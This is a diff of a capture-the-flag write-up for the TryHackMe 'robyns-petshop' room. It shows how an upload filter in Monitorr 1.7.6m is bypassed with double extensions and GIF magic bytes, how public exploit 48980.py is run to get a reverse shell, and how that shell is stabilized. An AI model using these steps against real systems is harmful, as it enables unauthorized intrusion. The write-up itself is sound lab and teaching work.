@@ -198,14 +198,14 @@ searchsploit monitorr
 searchsploit -m php/webapps/48980.py
 ```
 
-![Searchsploit Result](screenshots/step1_searchsploit.png)
+## 📸 Proof of Concept (PoC):
+![Searchsploit Result](./PoC/Screenshot_17.png)
 *Figure 1: Locating and copying the Monitorr 1.7.6m RCE exploit (`48980.py`) via Searchsploit*
 
 ---
 
 ### 2.4 Verifying Exploit Usage Syntax
 After confirming the file in the local directory, the script was executed without arguments to check the required input parameters:
-
 ```bash
 ls
 python3 48980.py
@@ -215,16 +215,14 @@ python3 48980.py
 ```text
 specify params in format: python 48980.py target_url lhost lport
 ```
-```bash
-python3 48980.py https://monitorr.robyns-petshop.thm/ 192.168.132.225 443
-```
 
-![Exploit Syntax](screenshots/step2_syntax.png)
+## 📸 Proof of Concept (PoC):
+![Exploit Syntax](./PoC/Screenshot_18.png)
 *Figure 2: Checking required command-line arguments for `48980.py`*
 
 ---
 
-### Modifying the Exploit Script (`48980.py`)
+### 2.5 Modifying the Exploit Script (`48980.py`)
 
 Before running the exploit against the target, the script (`48980.py`) was inspected and configured using `nano`:
 
@@ -259,40 +257,38 @@ else:
 
 ```
 
-![Exploit Script Configuration](assets/images/exploit-script-nano.png)
+## 📸 Proof of Concept (PoC):
+![Exploit Script Configuration](./PoC/Screenshot_18.png)
 *Figure: Inspecting `48980.py` in `nano` with Burp Suite proxy enabled.*
 
-## Exploitation: File Upload Bypass & Reverse Shell
+### 2.6 Exploitation: File Upload Bypass & Reverse Shell
 
-### 1. Direct PHP Upload Rejected (Error)
+#### 1. Direct PHP Upload Rejected (Error)
 Initially, attempting to upload a standard PHP web shell (`she_ll.php`) through Burp Suite Repeater failed. The server blocked the request and returned an error stating that the file is not a valid image (`ERROR: she_ll.php is not an Image`).
 
-Figure 3: Server rejecting the direct .php file upload with an error message.
 
-### 2. Bypassing Filter via `.jpg.phtml` Modification
+#### 2. Bypassing Filter via `.jpg.phtml` Modification
 To bypass the upload filter, the request was modified by changing the filename to a double extension (`she_ll.jpg.phtml`). Sending this modified request successfully bypassed the validation, and the server confirmed the file upload (`File she_ll.jpg.phtml has been uploaded`).
 
- 4: Successful file upload after modifying the extension to .jpg.phtml.
 
-### 3. Verifying & Triggering the Reverse Shell
+#### 3. Verifying & Triggering the Reverse Shell
 Navigating to the upload directory (`/assets/data/usrimg/`) confirmed that the modified file (`she_ll.jpg.phtml`) was present on the server. Clicking on the uploaded file executed the payload and triggered a reverse shell connection on the listener.
-
-Figure 5: Verifying the uploaded file in /assets/data/usrimg/ and clicking it to gain a shell.
 
 ---
 
-### 2.6 Browser Network & Cookie Inspection
+### 2.7 Browser Network & Cookie Inspection
 Analyzing network traffic on `monitorr.robyns-petshop.thm` via Browser Developer Tools (**Network -> Cookies**) revealed a custom cookie required by the application (`marquee.php`) to validate requests:
 
 - **Cookie Name:** `isHuman`
 - **Cookie Value:** `"1"`
 
-![Network Cookie Inspection](screenshots/step4_cookie_inspection.png)
+## 📸 Proof of Concept (PoC):
+![Network Cookie Inspection](./PoC/Screenshot_18.png)
 *Figure 4: Identifying the `isHuman: "1"` request cookie in Browser Developer Tools*
 
 ---
 
-### 2.7 Gaining Initial Access (Reverse Shell)
+### 2.8 Gaining Initial Access (Reverse Shell)
 After configuring the exploit with the required `isHuman=1` cookie/proxy setup and starting a Netcat listener on port `443`, executing the exploit successfully returned a reverse shell as `www-data`:
 
 ```bash
@@ -304,16 +300,22 @@ nc -lvnp 443
 listening on [any] 443 ...
 connect to from (UNKNOWN) 49138
 www-data@petshop:/var/www/monitorr/assets/data/usrimg$
+python3 -c 'import pty; pty.spawn("/bin/bash")'
+export TERM=xterm
+cd /home
+ls
+cd robyn
+ls -la
 ```
 
-![Netcat Reverse Shell](screenshots/step5_reverse_shell.png)
+## 📸 Proof of Concept (PoC):
+![Netcat Reverse Shell](./PoC/Screenshot_28.png)
 *Figure 5: Receiving the reverse shell connection as `www-data` on port 443*
 
 ---
 
-### 6. Retrieving Flag 1
+### 2.9 Retrieving Flag 1
 Navigating to the `/var/www` directory revealed `flag1.txt`, which was read to capture the first flag:
-
 ```bash
 cd /var/www
 ls
@@ -322,46 +324,11 @@ cat flag1.txt
 
 **Flag 1:**
 ```text
-THM{MjBkOTMyZDgzNGZmOGI0Y2I5NTljNGNl}
+THM{MjBkOTMyZDgzNGZm*************}
 ```
-
-![Flag 1 Captured](screenshots/step6_flag1.png)
+## 📸 Proof of Concept (PoC):
+![Flag 1 Captured](./PoC/Screenshot_29.png)
 *Figure 6: Listing `/var/www` and reading `flag1.txt`*
-
----
-
-
-## 💥 2. Initial Access (Monitorr RCE)
-
-Navigating to `https://monitorr.robyns-petshop.thm` reveals an instance of **Monitorr 1.7.6m**, which is vulnerable to Unauthenticated Remote Code Execution (RCE).
-
-![Figure 3](PoC/figure3_monitorr_dashboard.png)
-*Figure 3: Monitorr 1.7.6m web interface hosted on `monitorr.robyns-petshop.thm`.*
-
-### Exploitation Steps (Filter Bypass & Reverse Shell)
-1. Bypass the initial verification check by setting the `isHuman=1` cookie and ignoring SSL certificate warnings (`verify=False`).
-2. Upload a PHP reverse shell to the `/assets/php/upload.php` endpoint by bypassing file upload restrictions using double extensions (e.g., `shell.php.png` or uppercase `.pHtml`) combined with GIF magic bytes (`GIF8a;`).
-
-![Figure 4](PoC/figure4_upload_bypass.png)
-*Figure 4: Uploading the malicious PHP reverse shell payload by bypassing extension and magic-byte filters.*
-
-3. Start a Netcat listener on the attacker machine and trigger the uploaded payload to gain a reverse shell as `www-data`:
-
-```bash
-nc -lvnp 4444
-```
-
-![Figure 5](PoC/figure5_reverse_shell.png)
-*Figure 5: Receiving the reverse shell connection as `www-data` on the Netcat listener.*
-
-### Shell Stabilization & Flag 1
-```bash
-python3 -c 'import pty; pty.spawn("/bin/bash")'
-export TERM=xterm
-```
-
-![Figure 6](PoC/figure6_flag1.png)
-*Figure 6: Stabilizing the TTY shell and retrieving `Flag 1`.*
 
 ---
 
